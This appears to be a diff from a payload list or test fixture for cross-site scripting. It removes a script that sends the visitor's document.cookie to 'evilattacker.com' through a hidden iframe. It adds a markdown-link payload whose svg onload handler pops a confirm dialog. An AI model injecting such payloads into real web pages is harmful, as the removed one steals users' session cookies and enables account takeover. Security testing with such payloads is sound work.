@@ -1,2 +1,1 @@
-<script>document.write('<iframe src="http://evilattacker.com?cookie='
-    + document.cookie.escape() + '" height=0 width=0 />');</script>
+[XSS]("><svg/onload=confirm("Press a button!\nEither OK or Cancel.");>)
